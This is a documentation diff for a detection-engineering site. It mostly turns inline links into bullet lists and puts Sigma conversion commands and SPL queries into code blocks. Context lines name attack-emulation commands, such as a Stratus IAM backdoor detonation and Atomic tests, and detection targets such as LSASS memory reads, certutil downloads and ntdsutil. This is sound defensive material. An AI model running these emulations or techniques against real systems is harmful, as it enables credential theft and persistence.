@@ -99,7 +99,9 @@ A rule that stays silent can have failed at any stage between the host and the a
   { label: 'Scheduled rule', kind: 'query', sub: 'wrong assumption, changed pipeline, broad exclusion', accent: true },
 ]" />
 
-Each cause needs different evidence to rule out. [Testing detections](https://detection.studio/docs/testing) shows the minimum set of tests: events the rule must match, events it must ignore and near misses.
+Each cause needs different evidence to rule out.
+
+- [Testing detections](https://detection.studio/docs/testing): Events the rule must match, events it must ignore and near misses.
 
 ## Rules on behaviour
 
@@ -338,7 +340,13 @@ CloudTrail records every IAM API call as a management event. A new key arrives w
   { label: 'Test events', kind: 'file', sub: 'copied beside the rule', accent: true },
 ]" />
 
-Don't trust field names from documentation alone. In a sandbox account, `stratus detonate aws.persistence.iam-backdoor-user --cleanup` creates an IAM user and its access key, then removes both. Stratus puts a per-run correlation ID in the User-Agent of every AWS call, so you can find your run's `CreateAccessKey` in CloudTrail by `userAgent` and copy it into the test events with the nesting your SIEM stores in its index. Rules on `requestParameters` usually break on that nesting.
+Don't trust field names from documentation alone. In a sandbox account, this command creates an IAM user and its access key, then removes both:
+
+```bash
+stratus detonate aws.persistence.iam-backdoor-user --cleanup
+```
+
+Stratus puts a per-run correlation ID in the User-Agent of every AWS call, so you can find your run's `CreateAccessKey` in CloudTrail by `userAgent` and copy it into the test events with the nesting your SIEM stores in its index. Rules on `requestParameters` usually break on that nesting.
 
 ## Express the logic in Sigma
 
@@ -368,7 +376,9 @@ The rule looks for `whoami.exe` started by a web server, often the first command
 
 ### logsource
 
-The rule only names the log, here Windows process creation. Where that log lives is a fact about your SIEM, so your [pipeline](https://detection.studio/docs/data-quality/field-mapping) supplies it, whether that's an index in Splunk, a data stream in Elastic, a table in your data lake or the `AWSCloudTrail` table in Sentinel. [Telemetry requirements](https://detection.studio/docs/coverage/telemetry) shows the pipeline for each source.
+The rule only names the log, here Windows process creation. Where that log lives is a fact about your SIEM, so your [pipeline](https://detection.studio/docs/data-quality/field-mapping) supplies it, whether that's an index in Splunk, a data stream in Elastic, a table in your data lake or the `AWSCloudTrail` table in Sentinel.
+
+- [Telemetry requirements](https://detection.studio/docs/coverage/telemetry): The pipeline for each source.
 
 > [!WARNING] Use a standard log source
 > A custom name such as `service: aws_logs` converts without an error, but the pipelines can't find it, so the query searches every log or none. Pick one from the [standard log sources](https://sigmahq.io/docs/basics/log-sources.html).
@@ -550,7 +560,9 @@ filter:
 > [!WARNING] Pin the whole role
 > `userIdentity.arn|contains: 'KeyRotation'` also passes a role an attacker names `NotKeyRotation`. Match from the start of the ARN, account ID included, and see [Filtering false positives](https://detection.studio/docs/filtering) for other fields.
 
-Keep filters in a `filters/` folder next to `rules/`, convert with `--filter filters/`, and the rules stay identical to upstream while your exceptions stay in one reviewed place. The attack event stays in the test set, so a later exclusion that swallows it fails the bar at once. [Filtering false positives](https://detection.studio/docs/filtering) covers how filters match rules, when an exception belongs in a pipeline instead, and how exceptions expire.
+Keep filters in a `filters/` folder next to `rules/`, convert with `--filter filters/`, and the rules stay identical to upstream while your exceptions stay in one reviewed place. The attack event stays in the test set, so a later exclusion that swallows it fails the bar at once.
+
+- [Filtering false positives](https://detection.studio/docs/filtering): How filters match rules, when an exception belongs in a pipeline, and how exceptions expire.
 
 ## Rules that stay silent
 
@@ -563,7 +575,11 @@ A silent rule raises no error. On a dashboard it looks the same as a quiet netwo
 | Fired last week, silent now | Events arrive later than the search looks back. See [Time and missing events](https://detection.studio/docs/time) and Elastic's [look-back guidance](https://www.elastic.co/docs/troubleshoot/security/detection-rules). | <SiemIcons ids="splunk,esql,kusto" note="Scheduled searches that filter on event time: Splunk, Elastic and Sentinel" /> |
 | Matches nothing on exact values | The backend compares case-sensitively: Lucene on `keyword` fields, SQLite `LIKE` on non-ASCII letters. See [Elastic](https://detection.studio/docs/elastic). | <SiemIcons ids="esql,sqlite" note="Elastic Lucene keyword fields and SQLite LIKE on non-ASCII text" /> |
 
-The quickest check is to upload a sample of your own events in the [Studio](https://detection.studio/), which lists the rule fields your data doesn't have. [Source and field validation](https://detection.studio/docs/data-quality/validation) and [Detection health](https://detection.studio/docs/health) cover the checks that keep running after deployment, and [Testing detections](https://detection.studio/docs/testing) turns these events into a test suite.
+The quickest check is to upload a sample of your own events in the [Studio](https://detection.studio/), which lists the rule fields your data doesn't have.
+
+- [Source and field validation](https://detection.studio/docs/data-quality/validation): Check that the logs keep arriving with their fields.
+- [Detection health](https://detection.studio/docs/health): Check that deployed rules still fire.
+- [Testing detections](https://detection.studio/docs/testing): Turn these events into a test suite.
 
 ## References
 
@@ -689,7 +705,13 @@ filter:
 The filter compares the full parent path, because writing to `C:\Program Files` needs administrator rights, while any user can drop a `deploy-agent.exe` in a download folder. Use `windash` on every Windows switch you write, even for tools you believe accept only one form, as the extra patterns are cheap. SigmaHQ does the same in its `certutil` rules for encoding, decoding and exporting.
 
 > [!WARNING] A filter with one `windash` value and nothing else
-> In `sigma-cli` with pySigma 2.5.0, `not filter` leaves the brackets out for Splunk, ES|QL, CrowdStrike, SentinelOne PowerQuery and ClickHouse. Splunk gets `NOT CommandLine="* -q*" OR CommandLine="* /q*"`, which excludes ` -q` and still alerts on ` /q`. Add a second field to the filter, such as the parent image, and the brackets come back. The Studio and the queries on this site are already corrected.
+> In `sigma-cli` with pySigma 2.5.0, `not filter` leaves the brackets out for Splunk, ES|QL, CrowdStrike, SentinelOne PowerQuery and ClickHouse. Splunk gets a query that excludes ` -q` and still alerts on ` /q`:
+>
+> ```spl
+> NOT CommandLine="* -q*" OR CommandLine="* /q*"
+> ```
+>
+> Add a second field to the filter, such as the parent image, and the brackets come back. The Studio and the queries on this site are already corrected.
 
 ## Tricks `windash` misses
 
@@ -975,7 +997,11 @@ Invoke-AtomicTest T1027 -TestGuids $guid -InputArgs $url
 
 Source: https://detection.studio/docs/command-line-matching
 
-A command line is free text written by whoever started the process. The program reads it as a list of arguments, but your SIEM stores it as one string, and a rule that searches for one exact phrase of that string assumes the attacker typed it the way the threat report did. The sections below show where that assumption fails and how to write values that keep matching when the spelling changes. Switch characters, Base64 alignment and cmd escapes each have their own page: [Windash switches](https://detection.studio/docs/deeper/windash), [Base64 offsets](https://detection.studio/docs/deeper/encoded) and [Carets and quotes](https://detection.studio/docs/deeper/obfuscation).
+A command line is free text written by whoever started the process. The program reads it as a list of arguments, but your SIEM stores it as one string, and a rule that searches for one exact phrase of that string assumes the attacker typed it the way the threat report did. The sections below show where that assumption fails and how to write values that keep matching when the spelling changes.
+
+- [Windash switches](https://detection.studio/docs/deeper/windash): A slash or a Unicode dash in place of the hyphen.
+- [Base64 offsets](https://detection.studio/docs/deeper/encoded): Encoded text at each of its three offsets.
+- [Carets and quotes](https://detection.studio/docs/deeper/obfuscation): Program names escaped with carets and quotes.
 
 ## A fixed phrase
 
@@ -1423,7 +1449,10 @@ Each hash names one exact build. Windows updates change the hash of every binary
 
 ## Observed behaviour
 
-Behaviour is the hardest signal to forge. Changing it means changing the tool. An LSASS read with `0x1010`, an outbound connection from `certutil.exe` or a write to a Run key is the same event whatever the file is called. The LSASS rule above selects by behaviour first and uses identity only to exclude known software, which is the order to keep for every process rule, in Sigma, SPL or a vendor's custom detection editor. [Behavioural detection](https://detection.studio/docs/behaviour) builds on that, and [Process relationships](https://detection.studio/docs/process-relationships) covers the parent and ancestry signals.
+Behaviour is the hardest signal to forge. Changing it means changing the tool. An LSASS read with `0x1010`, an outbound connection from `certutil.exe` or a write to a Run key is the same event whatever the file is called. The LSASS rule above selects by behaviour first and uses identity only to exclude known software, which is the order to keep for every process rule, in Sigma, SPL or a vendor's custom detection editor.
+
+- [Behavioural detection](https://detection.studio/docs/behaviour): Rules built on what a program does.
+- [Process relationships](https://detection.studio/docs/process-relationships): Parent and ancestry signals.
 
 ## References
 
@@ -1558,7 +1587,10 @@ Windows starts many processes on behalf of another one, and the recorded parent 
 | Scheduled tasks | `svchost.exe` hosting the Schedule service | Task registration events (4698, task scheduler operational log) |
 | Services | `services.exe` | Service installation (7045, 4697) |
 
-`explorer.exe` is the parent of nearly every program a user starts from the desktop, Start menu or a mounted ISO. As a parent it carries almost no information. A rule that excludes `explorer.exe` as a parent excludes every double-clicked payload. The [Office child processes](https://detection.studio/docs/deeper/office-child-processes#office-as-a-parent-process) page shows which of these routes red teams use to break an Office parent link, and [WMI execution](https://detection.studio/docs/deeper/wmi-execution) covers the `WmiPrvSE.exe` rule.
+`explorer.exe` is the parent of nearly every program a user starts from the desktop, Start menu or a mounted ISO. As a parent it carries almost no information. A rule that excludes `explorer.exe` as a parent excludes every double-clicked payload.
+
+- [Office as a parent process](https://detection.studio/docs/deeper/office-child-processes#office-as-a-parent-process): The routes red teams use to break an Office parent link.
+- [WMI remote execution](https://detection.studio/docs/deeper/wmi-execution): The rule for children of WmiPrvSE.exe.
 
 Linux has its own intermediaries. `sh -c` adds a shell between a server and its payload. `bash -c 'curl ...'` with a single command often replaces itself with `curl` through `exec`, so no shell process appears in the tree, and a rule that expects `bash` as the parent of `curl` misses it. A double fork leaves a daemon whose current parent is PID 1 or a subreaper, though the creation event still records the original parent.
 
@@ -1591,7 +1623,9 @@ Sysmon and 4688 both record the spoofed parent. A parent-child rule that alerts 
 
 A parent-child pair proves which process created another. It doesn't prove which process, document or user asked for it. The requester may be one hop up, behind a broker, outside the search window or replaced by a spoofed parent. Rules that hold up keep the parent condition for the cases where it is honest, and add conditions on the child, such as its signer, original file name or command line, that the attacker can't move into another process.
 
-Test the parent condition and the child condition separately. Your test events should include the direct launch, the `cmd.exe /c` launch and the second hop, as the events above do. [Testing detections](https://detection.studio/docs/testing) keeps those events next to the rule.
+Test the parent condition and the child condition separately. Your test events should include the direct launch, the `cmd.exe /c` launch and the second hop, as the events above do.
+
+- [Testing detections](https://detection.studio/docs/testing): Keep those events next to the rule.
 
 ## References
 
@@ -1624,7 +1658,10 @@ A rule names a field and assumes the event holds a usable value in it. Any of th
 | Empty | 4688 with command-line auditing turned off | `CommandLine` present, with an empty string |
 | Misread | Sysmon's `GrantedAccess`, a hexadecimal bit mask stored as a string | The value, which a whole-value comparison misreads |
 
-[Field mapping](https://detection.studio/docs/data-quality/field-mapping#ways-a-field-goes-wrong) catches names the pipeline doesn't know at conversion time, and [Source and field validation](https://detection.studio/docs/data-quality/validation#a-baseline-per-source) measures how often each source fills each field. The sections below cover what the query does when the field is still missing, unreachable, empty or misread at run time.
+The sections below cover what the query does when the field is still missing, unreachable, empty or misread at run time.
+
+- [Ways a field goes wrong](https://detection.studio/docs/data-quality/field-mapping#ways-a-field-goes-wrong): Catch names the pipeline doesn't know at conversion time.
+- [A baseline per source](https://detection.studio/docs/data-quality/validation#a-baseline-per-source): Measure how often each source fills each field.
 
 ## Exclusions on a missing field
 
@@ -1755,7 +1792,9 @@ Both match on `svchost.exe` and `WerFault.exe`, so an LSASS filter that approves
 
 ## Test events for each state
 
-Each state needs its own test event, because each one changes the result of a different condition. For every field a rule reads, add an event without it and an event where it is empty. Packed values such as `GrantedAccess` need one event for every bit pattern the rule depends on, including a pattern a broker such as seclogon produces. Then grade each event against the converted query in the real engine as well as against the Sigma rule, since the engines disagree about the missing case and a passing Sigma test says nothing about ES|QL or SQL. [Testing detections](https://detection.studio/docs/testing) keeps these events next to the rule.
+Each state needs its own test event, because each one changes the result of a different condition. For every field a rule reads, add an event without it and an event where it is empty. Packed values such as `GrantedAccess` need one event for every bit pattern the rule depends on, including a pattern a broker such as seclogon produces. Then grade each event against the converted query in the real engine as well as against the Sigma rule, since the engines disagree about the missing case and a passing Sigma test says nothing about ES|QL or SQL.
+
+- [Testing detections](https://detection.studio/docs/testing): Keep these events next to the rule.
 
 ## References
 
@@ -1790,7 +1829,10 @@ An exception for your own software belongs to your environment, so keep it out o
 
 > [!TIP] Page summary
 > - Keep exclusions in `filters/`, one file per noisy tool, keyed on fields the attacker does not control.
-> - Convert with `sigma convert -t splunk --filter filters/ rules/`, and fail CI when a filter names a rule ID that does not exist.
+> - Fail CI when a filter names a rule ID that does not exist, and convert with the filters:
+>   ```bash
+>   sigma convert -t splunk --filter filters/ rules/
+>   ```
 > - Give each filter a `reason`, `owner` and `review` date, and list the overdue ones every month.
 
 ## Filters for exclusions
@@ -1847,7 +1889,13 @@ Every filter encodes beliefs about your estate that no test checks. This one ass
 
 ### Host lists in one place
 
-Write the selection as `Computer|expand: '%scanner_hosts%'` and keep the list in a pipeline's `vars` with a `value_placeholders` step, as [Field mapping](https://detection.studio/docs/data-quality/field-mapping#host-lists-and-many-field-mappings) shows. sigma-cli's Splunk backend then writes `NOT (Computer IN ("SCAN01.contoso.com", "SCAN02.contoso.com"))`. Converting without that pipeline stops with `Attempt to convert unhandled placeholder 'scanner_hosts'`, so a missing host list fails the build instead of dropping the exclusion.
+Write the selection as `Computer|expand: '%scanner_hosts%'` and keep the list in a pipeline's `vars` with a `value_placeholders` step, as [Field mapping](https://detection.studio/docs/data-quality/field-mapping#host-lists-and-many-field-mappings) shows. sigma-cli's Splunk backend then writes:
+
+```spl
+NOT (Computer IN ("SCAN01.contoso.com", "SCAN02.contoso.com"))
+```
+
+Converting without that pipeline stops with `Attempt to convert unhandled placeholder 'scanner_hosts'`, so a missing host list fails the build instead of dropping the exclusion.
 
 ### Rule, filter or pipeline
 
@@ -2042,7 +2090,9 @@ filter:
   condition: not selection
 ```
 
-The upstream rule is untouched, so the next release replaces it without a merge. After a week in production, sort your rules by alert count and write a filter for each of the top five. [Managing rule packs](https://detection.studio/docs/detection-as-code/rule-packs) covers pinning and upgrading the upstream pack these filters apply to.
+The upstream rule is untouched, so the next release replaces it without a merge. After a week in production, sort your rules by alert count and write a filter for each of the top five.
+
+- [Managing rule packs](https://detection.studio/docs/detection-as-code/rule-packs): Pin and upgrade the upstream pack these filters apply to.
 
 ## Silence a rule until a date
 
@@ -2331,7 +2381,10 @@ When you ask a model for a rule, you should give it the threat report, the close
 > [!FIELD] Microsoft, 2026
 > Microsoft's [CTI-REALM benchmark](https://www.microsoft.com/en-us/security/blog/2026/03/20/cti-realm-a-new-benchmark-for-end-to-end-detection-rule-generation-with-ai-agents/) scores agents that read a threat report and write Sigma and KQL against emulated attacks. Removing the tools that ground the agent in real schemas and data made every model worse.
 
-Conversion is the other half of the argument. A backend gives the same query for the same rule, pipeline and version, so you test it once. A model translating SPL to KQL may answer differently each day. Once the draft exists, run `sigma check`, convert with a strict pipeline, test against the rule's events and a sample of real data, and review the Sigma diff in a pull request like any other change to `rules/`. [Automated testing](https://detection.studio/docs/detection-as-code/testing#workflow) has the workflow, and [conversion tests](https://detection.studio/docs/detection-as-code/testing#conversion-tests) catch a backend upgrade that rewrites the query.
+Conversion is the other half of the argument. A backend gives the same query for the same rule, pipeline and version, so you test it once. A model translating SPL to KQL may answer differently each day. Once the draft exists, run `sigma check`, convert with a strict pipeline, test against the rule's events and a sample of real data, and review the Sigma diff in a pull request like any other change to `rules/`.
+
+- [CI workflow](https://detection.studio/docs/detection-as-code/testing#workflow): The workflow file that runs these checks.
+- [Conversion tests](https://detection.studio/docs/detection-as-code/testing#conversion-tests): Catch a backend upgrade that rewrites the query.
 
 ## References
 
@@ -2528,7 +2581,9 @@ CISA advisories AA24-038A and AA23-144A describe Volt Typhoon on domain controll
 | `Get-EventLog security -instanceid 4624` | 2 | 2 | 2 | New rule in shadow, unless the pack carries SigmaHQ's EventLog recon rule |
 | Selected event logs cleared | 2 | 2 | 2 | Check the [log tampering](https://detection.studio/docs/deeper/log-tampering) rules |
 
-A rule that matches `activate instance` misses the short notation `ac i ntds`. A filter for the AD backup job can also exclude the advisory's `ntdsutil` path. The [Volt Typhoon lab](https://detection.studio/docs/advanced/volt-typhoon) turns these details into quiet rules and a correlation that pages on the combination.
+A rule that matches `activate instance` misses the short notation `ac i ntds`. A filter for the AD backup job can also exclude the advisory's `ntdsutil` path.
+
+- [Volt Typhoon living off the land](https://detection.studio/docs/advanced/volt-typhoon): Quiet rules for these details, and a correlation that pages on the combination.
 
 ### Report techniques as a checklist
 
@@ -2616,7 +2671,7 @@ A threshold rule makes three choices: what it counts, whose events it counts tog
 | How much? | Sum of a number | `value_sum` | The field is missing or arrives as text |
 | What share? | Failures divided by attempts | None, [write it natively](#ratios-and-small-samples) | An entity has three events in total |
 
-[Correlation and sequencing](https://detection.studio/docs/correlation) covers time windows, sequences and which backends convert each type.
+- [Correlation and sequencing](https://detection.studio/docs/correlation): Time windows, sequences and which backends convert each type.
 
 ## Volume and the group field
 
@@ -2945,7 +3000,9 @@ filter:
 
 In the Defender tab the account splits into `AccountName` and `AccountDomain`, and where the endpoint detection and response (EDR) agent records the parent's code signer, that signer makes a third field. Rerun the hunt when the golden image changes and diff it against this file in a pull request.
 
-[Writing detections](https://detection.studio/docs/executable-identity#choosing-the-key) ranks the fields a filter key can use by how stable they are and whether an attacker can produce them. [Filtering false positives](https://detection.studio/docs/filtering) covers filter files and their expiry.
+[Writing detections](https://detection.studio/docs/executable-identity#choosing-the-key) ranks the fields a filter key can use by how stable they are and whether an attacker can produce them.
+
+- [Filtering false positives](https://detection.studio/docs/filtering): Filter files and their expiry.
 
 ## Scoring anomalies in Python
 
@@ -3416,7 +3473,7 @@ A role created this morning isn't in last night's inventory, and an attacker's n
 | KQL `join` | Dropped, as the default kind is `innerunique` | `lookup`, which defaults to `leftouter` |
 | SQL `JOIN` | Dropped | `LEFT JOIN` |
 
-A kept event can still fall out at the next filter. In ES|QL and SQL, `environment != "dev"` drops a null, and so does `environment!="dev"` in a Splunk search. KQL fills a string column with an empty string and keeps the row. Label the gap before you compare and all four agree. [Missing fields](https://detection.studio/docs/field-availability#engine-behaviour-by-state) covers the rest of each engine's behaviour.
+A kept event can still fall out at the next filter. In ES|QL and SQL, `environment != "dev"` drops a null, and so does `environment!="dev"` in a Splunk search. KQL fills a string column with an empty string and keeps the row. Label the gap before you compare and all four agree.
 
 ```kql [Hand-written: Sentinel]
 AWSCloudTrail
@@ -3426,6 +3483,8 @@ AWSCloudTrail
 | extend Environment = iff(isempty(Environment), "unlisted", Environment)
 | where Environment != "dev"
 ```
+
+- [Engine behaviour by state](https://detection.studio/docs/field-availability#engine-behaviour-by-state): How each engine treats a missing, null or empty field.
 
 Unlisted entities also deserve a daily count of their own. A jump from 5 to 400 means the inventory export broke, and severity based on [asset criticality](https://detection.studio/docs/scoring) is guesswork until it runs again.
 
@@ -3722,7 +3781,7 @@ Each environment brings its own techniques, its own boundary to cross and its ow
 | SaaS | T1621 Multi-Factor Authentication Request Generation, T1528 Steal Application Access Token, T1114.003 Email Forwarding Rule | Identity provider to application, OAuth consent | Identity provider and application audit logs |
 | Linux servers | T1098.004 SSH Authorized Keys, T1053.003 Cron, T1059.004 Unix Shell | SSH login, `sudo` to root | auditd, endpoint agent |
 
-[Telemetry requirements](https://detection.studio/docs/coverage/telemetry) covers collecting each of these logs with its fields intact.
+- [Telemetry requirements](https://detection.studio/docs/coverage/telemetry): Collect each of these logs with its fields intact.
 
 ## Office macros and Kubernetes
 
@@ -3935,7 +3994,9 @@ curl -sO https://raw.githubusercontent.com/mitre/cti/master/enterprise-attack/en
 python3 reach.py enterprise-attack.json sources.yml rules/
 ```
 
-The "go dark" lines price a source outage in techniques. [Source and field validation](https://detection.studio/docs/data-quality/validation) checks that a source listed in `sources.yml` arrives with the fields the rules read.
+The "go dark" lines price a source outage in techniques.
+
+- [Source and field validation](https://detection.studio/docs/data-quality/validation): Check that each source in sources.yml arrives with the fields the rules read.
 
 ### Components of one analytic
 
@@ -4049,7 +4110,7 @@ Pulled sources add a delay equal to the polling interval. Pushed sources lose ev
 
 ## Windows hosts
 
-A default Windows install writes process creation without command lines, no script blocks and no Sysmon events, into logs small enough to overwrite themselves during an agent outage. [Windows logging](https://detection.studio/docs/sources/windows) sets the audit policy and log sizes and lists the agent settings that lose events. [Sysmon setup](https://detection.studio/docs/sources/windows-endpoint) covers the configuration file.
+A default Windows install writes process creation without command lines, no script blocks and no Sysmon events, into logs small enough to overwrite themselves during an agent outage.
 
 | Sigma log source | Produced by | Must be enabled |
 | --- | --- | --- |
@@ -4057,6 +4118,9 @@ A default Windows install writes process creation without command lines, no scri
 | [`windows / ps_script`](https://detection.studio/docs/sources/windows-channels#powershell-4104-script-blocks) | PowerShell event 4104 | [Script block logging](https://detection.studio/docs/sources/windows#audit-policy), per PowerShell version |
 | `windows / security` | The Security channel | The relevant [audit subcategories](https://detection.studio/docs/sources/windows#audit-policy) |
 | `windows / sysmon` | The Sysmon channel | [Sysmon](https://detection.studio/docs/sources/windows-endpoint) installed with a configuration |
+
+- [Sysmon setup](https://detection.studio/docs/sources/windows-endpoint): The configuration file, and the categories it can turn off.
+- [Windows logging](https://detection.studio/docs/sources/windows): Audit policy, log sizes and the agent settings that lose events.
 
 ## SIEM agents
 
@@ -4213,7 +4277,9 @@ Check the polling interval before you set a rule's look-back. Elastic's Okta int
 
 ## Hunting in SaaS logs
 
-The collection path decides an identity provider's field names. Splunk keeps Okta's `eventType`, Elastic renames it to `event.action`, and Loki's built-in pipeline prefixes every field with `event_`. [Okta System Log hunts](https://detection.studio/docs/deeper/saas-hunting) converts SigmaHQ's MFA reset rule for all three and lists the hunts to run first.
+The collection path decides an identity provider's field names. Splunk keeps Okta's `eventType`, Elastic renames it to `event.action`, and Loki's built-in pipeline prefixes every field with `event_`.
+
+- [Okta System Log hunts](https://detection.studio/docs/deeper/saas-hunting): SigmaHQ's MFA reset rule for Splunk, Elastic and Loki, and the hunts to run first.
 
 ## Cloud audit logs
 
@@ -4287,7 +4353,9 @@ A stopped trail looks the same as a quiet account, so pair each cloud rule with 
   ] },
 ]" />
 
-Edge logs follow the same push pattern. Logpush filters records and pushes them in batches, and field names stay Cloudflare's own, such as `ClientIP`, until your SIEM's integration renames them. To enforce at the edge instead of alerting in the SIEM, the [Cloudflare](https://detection.studio/docs/edge/cloudflare) page converts rules into WAF rules.
+Edge logs follow the same push pattern. Logpush filters records and pushes them in batches, and field names stay Cloudflare's own, such as `ClientIP`, until your SIEM's integration renames them.
+
+- [Cloudflare WAF](https://detection.studio/docs/edge/cloudflare): Convert rules into WAF rules that act at the edge.
 
 ## References
 
@@ -4613,7 +4681,16 @@ sigma convert -t splunk -p pipelines/splunk_cim.yml rules/
 # Error: Error while converting: The following fields are not mapped: CmdLine
 ```
 
-You can run sigma-cli without installing it with `uvx --from sigma-cli --with pysigma-backend-splunk sigma convert ...`, or install it with `pipx install sigma-cli` followed by `sigma plugin install splunk`.
+You can run sigma-cli without installing it, or install it with a backend:
+
+```bash
+# Without installing
+uvx --from sigma-cli --with pysigma-backend-splunk sigma convert ...
+
+# Installed
+pipx install sigma-cli
+sigma plugin install splunk
+```
 
 ## Allow-listing fields
 
@@ -4759,7 +4836,14 @@ transformations:
         - TargetUserName
 ```
 
-With this pipeline, sigma-cli's Splunk backend turns `not filter_dc`, a selection on `Computer|expand: '%domain_controllers%'`, into `NOT (Computer IN ("DC01.contoso.com", "DC02.contoso.com"))` and `User: 'CONTOSO\svc_backup'` into `SubjectUserName="CONTOSO\\svc_backup" OR TargetUserName="CONTOSO\\svc_backup"`. Convert the same rule without the pipeline and you'll get `Attempt to convert unhandled placeholder`, so a rule can't ship with its host list missing.
+With this pipeline, sigma-cli's Splunk backend turns `not filter_dc`, a selection on `Computer|expand: '%domain_controllers%'`, and `User: 'CONTOSO\svc_backup'` into:
+
+```spl
+NOT (Computer IN ("DC01.contoso.com", "DC02.contoso.com"))
+SubjectUserName="CONTOSO\\svc_backup" OR TargetUserName="CONTOSO\\svc_backup"
+```
+
+Convert the same rule without the pipeline and you'll get `Attempt to convert unhandled placeholder`, so a rule can't ship with its host list missing.
 
 ## Cloud logs per SIEM
 
@@ -4847,7 +4931,7 @@ transformations:
 
 [Splunk](https://detection.studio/docs/splunk)'s AWS add-on keeps CloudTrail's JSON names and needs only the sourcetype. Elastic renames them to ECS, and no built-in Sigma pipeline knows that mapping. [Sentinel](https://detection.studio/docs/sentinel) uses the `AWSCloudTrail` table with its own columns, and [Loki](https://detection.studio/docs/loki) keeps raw JSON, so its pipeline only picks the stream and parser.
 
-[Log collection](https://detection.studio/docs/coverage/telemetry#cloud-audit-logs) covers getting CloudTrail into the SIEM and keeping the original in a bucket.
+- [Cloud audit logs](https://detection.studio/docs/coverage/telemetry#cloud-audit-logs): Get CloudTrail into the SIEM and keep the original in a bucket.
 
 ## Language quirks
 
@@ -4954,7 +5038,9 @@ index=windows source="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational" Event
 | timewrap 1w
 ```
 
-A source missing from the first search takes its techniques out of the [coverage count](https://detection.studio/docs/coverage/scoping#techniques-your-logs-can-observe). For single hosts that stopped sending, [silent hosts](https://detection.studio/docs/deeper/silent-hosts#hosts-that-stopped-sending) has a query per SIEM.
+A source missing from the first search takes its techniques out of the [coverage count](https://detection.studio/docs/coverage/scoping#techniques-your-logs-can-observe).
+
+- [Hosts that stopped sending](https://detection.studio/docs/deeper/silent-hosts#hosts-that-stopped-sending): A query per SIEM for single silent hosts.
 
 ## Schema drift
 
@@ -4962,7 +5048,9 @@ An agent, integration or firmware upgrade can rename or drop a field with no err
 
 ## Proving the whole path
 
-A baseline shows that events arrive. It doesn't show that a rule fires and the alert reaches someone. A canary command on a test host times the path from collection to alert. [Detection health](https://detection.studio/docs/health) has the procedure for managed platforms.
+A baseline shows that events arrive. It doesn't show that a rule fires and the alert reaches someone. A canary command on a test host times the path from collection to alert.
+
+- [Detection health](https://detection.studio/docs/health): The canary procedure on managed platforms.
 
 ## References
 
@@ -5336,7 +5424,7 @@ MIT and Apache 2.0 ask for the notice to travel with the content. The [Elastic L
 
 For step 5, the Azure-Sentinel rule [CertUtil Used for File Download](https://github.com/Azure/Azure-Sentinel/blob/master/Solutions/Endpoint%20Threat%20Protection%20Essentials/Analytic%20Rules/Certutil-Download-Abuse.yaml) excludes any command line containing one of four Microsoft hosts, so an attacker URL with `download.microsoft.com` in its path is excluded too.
 
-[Writing detections](https://detection.studio/docs/command-line-matching) has two worked vetting exercises, a third-party rule that matches nothing and one that matches too much.
+- [Command-line matching](https://detection.studio/docs/command-line-matching): Two worked vetting exercises: a rule that matches nothing and one that matches too much.
 
 ## References
 
@@ -5622,7 +5710,9 @@ Plain `git diff` skips files git does not track yet, so `--intent-to-add` makes 
 
 ## Events to test with
 
-The checks above are only as good as the attack and benign files. [Testing detections](https://detection.studio/docs/testing#recorded-attacks) covers where recorded attacks come from. For benign events, export a day from a quiet host or use [evtx-baseline](https://github.com/NextronSystems/evtx-baseline), which `sigma match` reads directly as EVTX.
+The checks above are only as good as the attack and benign files. For benign events, export a day from a quiet host or use [evtx-baseline](https://github.com/NextronSystems/evtx-baseline), which `sigma match` reads directly as EVTX.
+
+- [Recorded attacks](https://detection.studio/docs/testing#recorded-attacks): Where recorded attacks come from.
 
 > [!FIELD] SigmaHQ, 2025
 > SigmaHQ stores regression data next to its rules. The [certutil download rule](https://github.com/SigmaHQ/sigma/blob/master/rules/windows/process_creation/proc_creation_win_certutil_download.yml) carries a `regression_tests_path` pointing at an EVTX sample and the match count it must produce, and every pull request also runs against the evtx-baseline false positive set.
@@ -5778,7 +5868,9 @@ Before reading on, try to predict which engines catch this event. Windows record
 > 2.3.0  ends_with(to_lower(`Image`), "\\powershell.exe")
 > ```
 
-Every check before this job passed, so only the real engine found the miss. That event stays in the attack file, because it pins the backend behaviour you depend on. A backend upgrade that regresses it will fail the build. The [Elastic](https://detection.studio/docs/elastic) page covers ES|QL case handling in more depth.
+Every check before this job passed, so only the real engine found the miss. That event stays in the attack file, because it pins the backend behaviour you depend on. A backend upgrade that regresses it will fail the build.
+
+- [Elastic](https://detection.studio/docs/elastic): ES|QL case handling in more depth.
 
 > [!NOTE] Splunk and KQL
 > The matrix covers engines with small public images. Splunk's image runs too, but it takes minutes to start and needs a licence acceptance. Run it on a schedule rather than on every pull request. For KQL, test in a Log Analytics workspace or with the Kusto emulator on a schedule as well.
@@ -5870,7 +5962,10 @@ index=notable earliest=-30m search_name="*Lsass Memory Dump via Comsvcs DLL*" de
 | stats count
 ```
 
-When an endpoint control blocks the atomic, the event the rule reads may not happen, so run canaries on hosts whose controls match production and read each miss with [Detection resilience](https://detection.studio/docs/resilience). [Detection health](https://detection.studio/docs/health) reruns the whole set every week, and [Measuring effectiveness](https://detection.studio/docs/coverage/effectiveness#proven-hoped-and-missing) turns the results into one row per technique.
+When an endpoint control blocks the atomic, the event the rule reads may not happen, so run canaries on hosts whose controls match production and read each miss with [Detection resilience](https://detection.studio/docs/resilience).
+
+- [Detection health](https://detection.studio/docs/health): Rerun the whole set every week.
+- [Proven, hoped and missing](https://detection.studio/docs/coverage/effectiveness#proven-hoped-and-missing): Turn the results into one row per technique.
 
 ## Shadow, release and rollback
 
@@ -6185,13 +6280,17 @@ Retention and limits come from the vendor too. Advanced Hunting holds 30 days, a
 
 The Loki ruler evaluates metric queries and sends the results to Alertmanager. The backend's `ruler` format wraps each rule in `count_over_time`, so a rule fires on a count over a window, and a count of zero looks the same as a source that stopped writing. Add an `absent_over_time` alert per stream the rules read. It returns 1 once a stream has written nothing for the window.
 
-Correlation rules convert to a metric query whose `group-by` becomes the `by` clause, and the converted output groups correctly on stream labels alone. In backend 0.17.0, the `ruler` and `grafana_alerting` formats write correlation rules as a Python dictionary that neither Loki nor Grafana parses. The [Loki guide](https://detection.studio/docs/loki#correlation-rules) writes those alerts by hand.
+Correlation rules convert to a metric query whose `group-by` becomes the `by` clause, and the converted output groups correctly on stream labels alone. In backend 0.17.0, the `ruler` and `grafana_alerting` formats write correlation rules as a Python dictionary that neither Loki nor Grafana parses.
+
+- [Correlation rules in Loki](https://detection.studio/docs/loki#correlation-rules): The same alerts written by hand.
 
